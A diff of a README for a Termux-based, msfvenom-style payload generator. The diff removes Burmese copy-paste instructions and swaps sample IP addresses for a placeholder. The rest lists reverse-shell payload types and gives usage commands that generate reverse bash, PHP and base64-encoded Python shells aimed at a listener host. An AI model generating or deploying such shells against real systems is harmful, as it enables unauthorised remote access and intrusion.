@@ -35,15 +35,9 @@ java/reverse_java	Java reverse shell
 windows/x64/shell/reverse_tcp	PowerShell reverse shell	
 android/reverse_tcp	Android reverse shell	
 
-ဟုတ်ကဲ့၊ README.md အပိုင်း copy-paste လုပ်ရန်။
 
 ---
 
-README.md အတွက် အပိုင်း ၃ ခု
-
-အပိုင်း ၁: Header (အပေါ်ဆုံး)
-
-```markdown
 # Termux Toolkit Bundle
 
 [![Version](https://img.shields.io/badge/version-2.2-blue)]()
@@ -54,7 +48,6 @@ msfvenom-style payload generator for Termux (Android).
 
 ---
 
-အပိုင်း ၂: Install + Usage (အလယ်)
 
 ```markdown
 ## Install
@@ -83,7 +76,7 @@ tpg -p php/reverse_php LHOST=192.168.1.10 LPORT=4444 -o shell.php
 
 ---
 
-### အပိုင်း ၃: Footer (အောက်ဆုံး)
+
 
 ```markdown
 ## Disclaimer
@@ -102,14 +95,12 @@ MIT License
 
 ---
 
-Copy-Paste အပြည့်စုံ
 
 ```bash
 cd ~/termux-toolkit-bundle
 nano README.md
 ```
 
-အောက်က အကုန် paste:
 
 ```markdown
 # Termux Toolkit Bundle
@@ -138,10 +129,10 @@ tpg -l
 tpg -p cmd/unix/reverse_bash LHOST=192.168.1.10 LPORT=4444
 
 # Save to file
-tpg -p php/reverse_php LHOST=192.168.1.10 LPORT=4444 -o shell.php
+tpg -p php/reverse_php LHOST=ip LPORT=4444 -o shell.php
 
 # Base64 encode
-tpg -p cmd/unix/reverse_python LHOST=10.0.0.5 LPORT=8080 -f base64
+tpg -p cmd/unix/reverse_python LHOST=ip LPORT=8080 -f base64
 ```
 
 Payloads
